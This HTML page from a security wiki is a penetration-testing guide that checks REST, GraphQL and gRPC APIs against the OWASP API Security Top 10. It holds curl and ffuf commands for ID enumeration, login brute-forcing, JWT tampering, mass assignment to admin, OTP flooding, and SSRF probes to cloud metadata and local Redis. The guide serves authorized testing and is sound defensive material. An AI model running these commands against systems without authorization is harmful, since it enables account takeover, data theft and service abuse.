@@ -1,0 +1,388 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing API Security with OWASP Top 10 | risks.dev</title>
+<meta name="description" content="Systematically assesses REST, GraphQL, and gRPC API endpoints against the OWASP API Security Top 10 (2023) using Burp Suite and Postman for automated...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-api-security-with-owasp-top-10">
+<meta property="og:title" content="Testing API Security with OWASP Top 10 | risks.dev">
+<meta property="og:description" content="Systematically assesses REST, GraphQL, and gRPC API endpoints against the OWASP API Security Top 10 (2023) using Burp Suite and Postman for automated...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-api-security-with-owasp-top-10">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Testing API Security with OWASP Top 10</h1>
+<p class="lead">Systematically assesses REST, GraphQL, and gRPC API endpoints against the OWASP API Security Top 10 (2023) using Burp Suite and Postman for automated and manual testing. Use during authorized API penetration tests, before deploying new endpoints to production, or when validating API gateway controls and rate limiting.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized API penetration testing engagements</li>
+<li>When assessing REST, GraphQL, or gRPC APIs for security vulnerabilities</li>
+<li>Before deploying new API endpoints to production environments</li>
+<li>When reviewing API security posture against the OWASP API Security Top 10 (2023)</li>
+<li>For validating API gateway security controls and rate limiting effectiveness</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written scope document covering all API endpoints to be tested</li>
+<li><strong>Burp Suite Professional</strong>: For intercepting and modifying API requests</li>
+<li><strong>Postman</strong>: For organizing and executing API test collections</li>
+<li><strong>ffuf</strong>: For API endpoint and parameter fuzzing</li>
+<li><strong>curl/httpie</strong>: Command-line HTTP clients for manual testing</li>
+<li><strong>API documentation</strong>: Swagger/OpenAPI spec, GraphQL schema, or API docs</li>
+<li><strong>jq</strong>: JSON processor for parsing API responses (<code>apt install jq</code>)</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-discover-and-map-api-endpoints">Step 1: Discover and Map API Endpoints</h3>
+<p>Enumerate all available API endpoints and understand the API surface.</p>
+<pre tabindex="0"><code># If OpenAPI/Swagger spec is available, download it
+curl -s &quot;https://api.target.example.com/swagger.json&quot; | jq '.paths | keys[]'
+curl -s &quot;https://api.target.example.com/v2/api-docs&quot; | jq '.paths | keys[]'
+curl -s &quot;https://api.target.example.com/openapi.yaml&quot;
+
+# Fuzz for API endpoints
+ffuf -u &quot;https://api.target.example.com/api/v1/FUZZ&quot; \
+  -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt \
+  -mc 200,201,204,301,401,403,405 \
+  -fc 404 \
+  -H &quot;Content-Type: application/json&quot; \
+  -o api-enum.json -of json
+
+# Fuzz for API versions
+for v in v1 v2 v3 v4 beta internal admin; do
+  status=$(curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    &quot;https://api.target.example.com/api/$v/users&quot;)
+  echo &quot;$v: $status&quot;
+done
+
+# Check for GraphQL endpoint
+for path in graphql graphiql playground query gql; do
+  status=$(curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    -X POST -H &quot;Content-Type: application/json&quot; \
+    -d '{&quot;query&quot;:&quot;{__typename}&quot;}' \
+    &quot;https://api.target.example.com/$path&quot;)
+  echo &quot;$path: $status&quot;
+done</code></pre>
+<h3 id="s-step-2-test-api1-broken-object-level-authorization-bola">Step 2: Test API1 - Broken Object Level Authorization (BOLA)</h3>
+<p>Test whether users can access objects belonging to other users by manipulating IDs.</p>
+<pre tabindex="0"><code># Authenticate as User A and get their resources
+TOKEN_A=&quot;Bearer eyJhbGciOiJIUzI1NiIs...&quot;
+curl -s -H &quot;Authorization: $TOKEN_A&quot; \
+  &quot;https://api.target.example.com/api/v1/users/101/orders&quot; | jq .
+
+# Try accessing User B's resources with User A's token
+curl -s -H &quot;Authorization: $TOKEN_A&quot; \
+  &quot;https://api.target.example.com/api/v1/users/102/orders&quot; | jq .
+
+# Fuzz object IDs with Burp Intruder or ffuf
+ffuf -u &quot;https://api.target.example.com/api/v1/orders/FUZZ&quot; \
+  -w &lt;(seq 1 1000) \
+  -H &quot;Authorization: $TOKEN_A&quot; \
+  -mc 200 -t 10 -rate 50
+
+# Test IDOR with different ID formats
+# Numeric: /users/102
+# UUID: /users/550e8400-e29b-41d4-a716-446655440000
+# Encoded: /users/MTAy (base64)</code></pre>
+<h3 id="s-step-3-test-api2-broken-authentication">Step 3: Test API2 - Broken Authentication</h3>
+<p>Assess authentication mechanisms for weaknesses.</p>
+<pre tabindex="0"><code># Test for missing authentication
+curl -s &quot;https://api.target.example.com/api/v1/users&quot; | jq .
+
+# Test JWT token vulnerabilities
+# Decode JWT without verification
+echo &quot;eyJhbGciOiJIUzI1NiIs...&quot; | cut -d. -f2 | base64 -d 2&gt;/dev/null | jq .
+
+# Test &quot;alg: none&quot; attack
+# Header: {&quot;alg&quot;:&quot;none&quot;,&quot;typ&quot;:&quot;JWT&quot;}
+# Create unsigned token with modified claims
+
+# Test brute-force protection on login
+ffuf -u &quot;https://api.target.example.com/api/v1/auth/login&quot; \
+  -X POST -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;email&quot;:&quot;admin@target.com&quot;,&quot;password&quot;:&quot;FUZZ&quot;}' \
+  -w /usr/share/seclists/Passwords/Common-Credentials/top-1000.txt \
+  -mc 200 -t 5 -rate 10
+
+# Test password reset flow
+curl -s -X POST &quot;https://api.target.example.com/api/v1/auth/reset&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;email&quot;:&quot;victim@target.com&quot;}'
+
+# Check if token is in response body instead of email only</code></pre>
+<h3 id="s-step-4-test-api3-broken-object-property-level-authorization">Step 4: Test API3 - Broken Object Property Level Authorization</h3>
+<p>Test for excessive data exposure and mass assignment vulnerabilities.</p>
+<pre tabindex="0"><code># Check for excessive data in responses
+curl -s -H &quot;Authorization: $TOKEN_A&quot; \
+  &quot;https://api.target.example.com/api/v1/users/101&quot; | jq .
+# Look for: password hashes, SSNs, internal IDs, admin flags, PII
+
+# Test mass assignment - try adding admin properties
+curl -s -X PUT \
+  -H &quot;Authorization: $TOKEN_A&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;name&quot;:&quot;Test User&quot;,&quot;role&quot;:&quot;admin&quot;,&quot;is_admin&quot;:true}' \
+  &quot;https://api.target.example.com/api/v1/users/101&quot; | jq .
+
+# Test with PATCH method
+curl -s -X PATCH \
+  -H &quot;Authorization: $TOKEN_A&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;role&quot;:&quot;admin&quot;,&quot;balance&quot;:999999}' \
+  &quot;https://api.target.example.com/api/v1/users/101&quot; | jq .
+
+# Check if filtering parameters expose more data
+curl -s -H &quot;Authorization: $TOKEN_A&quot; \
+  &quot;https://api.target.example.com/api/v1/users/101?fields=all&quot; | jq .
+curl -s -H &quot;Authorization: $TOKEN_A&quot; \
+  &quot;https://api.target.example.com/api/v1/users/101?include=password,ssn&quot; | jq .</code></pre>
+<h3 id="s-step-5-test-api4-api6-rate-limiting-and-unrestricted-access-to-sensitive-flows">Step 5: Test API4/API6 - Rate Limiting and Unrestricted Access to Sensitive Flows</h3>
+<p>Verify rate limiting and resource consumption controls.</p>
+<pre tabindex="0"><code># Test rate limiting on authentication endpoint
+for i in $(seq 1 100); do
+  status=$(curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    -X POST -H &quot;Content-Type: application/json&quot; \
+    -d '{&quot;email&quot;:&quot;test@test.com&quot;,&quot;password&quot;:&quot;wrong&quot;}' \
+    &quot;https://api.target.example.com/api/v1/auth/login&quot;)
+  echo &quot;Attempt $i: $status&quot;
+  if [ &quot;$status&quot; == &quot;429&quot; ]; then
+    echo &quot;Rate limited at attempt $i&quot;
+    break
+  fi
+done
+
+# Test for unrestricted resource consumption
+# Large pagination
+curl -s -H &quot;Authorization: $TOKEN_A&quot; \
+  &quot;https://api.target.example.com/api/v1/users?limit=100000&amp;offset=0&quot; | jq '. | length'
+
+# GraphQL depth/complexity attack
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: $TOKEN_A&quot; \
+  -d '{&quot;query&quot;:&quot;{ users { friends { friends { friends { friends { name } } } } } }&quot;}' \
+  &quot;https://api.target.example.com/graphql&quot;
+
+# Test SMS/email flooding via OTP endpoint
+for i in $(seq 1 20); do
+  curl -s -X POST -H &quot;Content-Type: application/json&quot; \
+    -d '{&quot;phone&quot;:&quot;+1234567890&quot;}' \
+    &quot;https://api.target.example.com/api/v1/auth/send-otp&quot;
+done</code></pre>
+<h3 id="s-step-6-test-api5-broken-function-level-authorization">Step 6: Test API5 - Broken Function Level Authorization</h3>
+<p>Check for privilege escalation through administrative endpoints.</p>
+<pre tabindex="0"><code># Test admin endpoints with regular user token
+ADMIN_ENDPOINTS=(
+  &quot;/api/v1/admin/users&quot;
+  &quot;/api/v1/admin/settings&quot;
+  &quot;/api/v1/admin/logs&quot;
+  &quot;/api/v1/internal/config&quot;
+  &quot;/api/v1/users?role=admin&quot;
+  &quot;/api/v1/admin/export&quot;
+)
+
+for endpoint in &quot;${ADMIN_ENDPOINTS[@]}&quot;; do
+  for method in GET POST PUT DELETE; do
+    status=$(curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+      -X &quot;$method&quot; \
+      -H &quot;Authorization: $TOKEN_A&quot; \
+      -H &quot;Content-Type: application/json&quot; \
+      &quot;https://api.target.example.com$endpoint&quot;)
+    if [ &quot;$status&quot; != &quot;403&quot; ] &amp;&amp; [ &quot;$status&quot; != &quot;401&quot; ] &amp;&amp; [ &quot;$status&quot; != &quot;404&quot; ]; then
+      echo &quot;POTENTIAL ISSUE: $method $endpoint returned $status&quot;
+    fi
+  done
+done
+
+# Test HTTP method switching
+# If GET /admin/users returns 403, try:
+curl -s -X POST -H &quot;Authorization: $TOKEN_A&quot; \
+  &quot;https://api.target.example.com/api/v1/admin/users&quot;</code></pre>
+<h3 id="s-step-7-test-api7-api10-ssrf-misconfiguration-inventory-and-unsafe-consumption">Step 7: Test API7-API10 - SSRF, Misconfiguration, Inventory, and Unsafe Consumption</h3>
+<pre tabindex="0"><code># API7: Server-Side Request Forgery
+curl -s -X POST -H &quot;Authorization: $TOKEN_A&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;url&quot;:&quot;http://169.254.169.254/latest/meta-data/&quot;}' \
+  &quot;https://api.target.example.com/api/v1/fetch-url&quot;
+
+curl -s -X POST -H &quot;Authorization: $TOKEN_A&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;webhook_url&quot;:&quot;http://127.0.0.1:6379/&quot;}' \
+  &quot;https://api.target.example.com/api/v1/webhooks&quot;
+
+# API8: Security Misconfiguration
+# Check CORS policy
+curl -s -I -H &quot;Origin: https://evil.example.com&quot; \
+  &quot;https://api.target.example.com/api/v1/users&quot; | grep -i &quot;access-control&quot;
+
+# Check for verbose error messages
+curl -s -X POST -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;invalid&quot;: &quot;data' \
+  &quot;https://api.target.example.com/api/v1/users&quot;
+
+# Check security headers
+curl -s -I &quot;https://api.target.example.com/api/v1/health&quot; | grep -iE \
+  &quot;(x-frame|x-content|strict-transport|content-security|x-xss)&quot;
+
+# API9: Improper Inventory Management
+# Test deprecated API versions
+for v in v0 v1 v2 v3; do
+  curl -s -o /dev/null -w &quot;$v: %{http_code}\n&quot; \
+    &quot;https://api.target.example.com/api/$v/users&quot;
+done
+
+# API10: Unsafe Consumption of APIs
+# Test if the API blindly trusts third-party data
+# Check webhook/callback implementations for injection</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>BOLA (API1)</strong></td>
+<td>Broken Object Level Authorization - accessing objects belonging to other users</td>
+</tr>
+<tr>
+<td><strong>Broken Authentication (API2)</strong></td>
+<td>Weak authentication mechanisms allowing credential stuffing or token manipulation</td>
+</tr>
+<tr>
+<td><strong>BOPLA (API3)</strong></td>
+<td>Broken Object Property Level Authorization - excessive data exposure or mass assignment</td>
+</tr>
+<tr>
+<td><strong>Unrestricted Resource Consumption (API4)</strong></td>
+<td>Missing rate limiting enabling DoS or brute-force attacks</td>
+</tr>
+<tr>
+<td><strong>Broken Function Level Auth (API5)</strong></td>
+<td>Regular users accessing admin-level API functions</td>
+</tr>
+<tr>
+<td><strong>SSRF (API7)</strong></td>
+<td>Server-Side Request Forgery through API parameters accepting URLs</td>
+</tr>
+<tr>
+<td><strong>Security Misconfiguration (API8)</strong></td>
+<td>Missing security headers, verbose errors, permissive CORS</td>
+</tr>
+<tr>
+<td><strong>Improper Inventory (API9)</strong></td>
+<td>Undocumented, deprecated, or shadow API endpoints left exposed</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Burp Suite Professional</strong></td>
+<td>API interception, scanning, and manual testing</td>
+</tr>
+<tr>
+<td><strong>Postman</strong></td>
+<td>API collection management and automated test execution</td>
+</tr>
+<tr>
+<td><strong>ffuf</strong></td>
+<td>API endpoint and parameter fuzzing</td>
+</tr>
+<tr>
+<td><strong>Kiterunner</strong></td>
+<td>API endpoint discovery using common API path patterns</td>
+</tr>
+<tr>
+<td><strong>jwt_tool</strong></td>
+<td>JWT token analysis, manipulation, and attack automation</td>
+</tr>
+<tr>
+<td><strong>GraphQL Voyager</strong></td>
+<td>GraphQL schema visualization and introspection analysis</td>
+</tr>
+<tr>
+<td><strong>Arjun</strong></td>
+<td>HTTP parameter discovery for API endpoints</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-bola-in-e-commerce-api">Scenario 1: BOLA in E-commerce API</h3>
+<p>User A can access User B&#39;s order details by changing the order ID in <code>/api/v1/orders/{id}</code>. The API only checks authentication but not authorization on the object level.</p>
+<h3 id="s-scenario-2-mass-assignment-on-user-profile">Scenario 2: Mass Assignment on User Profile</h3>
+<p>The user update endpoint accepts a <code>role</code> field in the JSON body. By adding <code>&quot;role&quot;:&quot;admin&quot;</code> to a profile update request, a regular user escalates to administrator privileges.</p>
+<h3 id="s-scenario-3-deprecated-api-version-bypass">Scenario 3: Deprecated API Version Bypass</h3>
+<p>The <code>/api/v2/users</code> endpoint has proper rate limiting, but <code>/api/v1/users</code> (still active) has no rate limiting. Attackers use the old version to brute-force credentials.</p>
+<h3 id="s-scenario-4-graphql-introspection-data-leak">Scenario 4: GraphQL Introspection Data Leak</h3>
+<p>GraphQL introspection is enabled in production, exposing the entire schema including internal queries, mutations, and sensitive field names that are not used in the frontend.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## API Security Assessment Report
+
+**Target**: api.target.example.com
+**API Type**: REST (OpenAPI 3.0)
+**Assessment Date**: 2024-01-15
+**OWASP API Security Top 10 (2023) Coverage**
+
+| Risk | Status | Severity | Details |
+|------|--------|----------|---------|
+| API1: BOLA | VULNERABLE | Critical | /api/v1/orders/{id} - IDOR confirmed |
+| API2: Broken Auth | VULNERABLE | High | No rate limit on /auth/login |
+| API3: BOPLA | VULNERABLE | High | User role modifiable via mass assignment |
+| API4: Resource Consumption | VULNERABLE | Medium | No pagination limit enforced |
+| API5: Function Level Auth | PASS | - | Admin endpoints properly restricted |
+| API6: Unrestricted Sensitive Flows | VULNERABLE | Medium | OTP endpoint lacks rate limiting |
+| API7: SSRF | PASS | - | URL parameters properly validated |
+| API8: Misconfiguration | VULNERABLE | Medium | Verbose stack traces in error responses |
+| API9: Improper Inventory | VULNERABLE | Low | API v1 still accessible without docs |
+| API10: Unsafe Consumption | NOT TESTED | - | No third-party API integrations found |
+
+### Critical Finding: BOLA on Orders API
+Authenticated users can access any order by iterating order IDs.
+Tested range: 1-1000, 847 valid orders accessible.
+PII exposure: names, addresses, payment details.</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-api-security-with-owasp-top-10</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-postman">Postman</a>, <a href="/wiki/security-tools#t-ffuf">ffuf</a>, <a href="/wiki/security-tools#t-kiterunner">Kiterunner</a>, <a href="/wiki/security-tools#t-jwt-tool">jwt_tool</a>, <a href="/wiki/security-tools#t-graphql-voyager">GraphQL Voyager</a>, <a href="/wiki/security-tools#t-arjun">Arjun</a></li>
+<li><a href="/skills/testing-api-security-with-owasp-top-10/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-api-security-testing-with-postman">Performing API Security Testing with Postman</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-mass-assignment-in-rest-apis">Exploiting Mass Assignment in REST APIs</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-graphql-security-assessment">Performing GraphQL Security Assessment</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-graphql-depth-limit-attack">Performing GraphQL Depth Limit Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/conducting-api-security-testing">Conducting API Security Testing</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
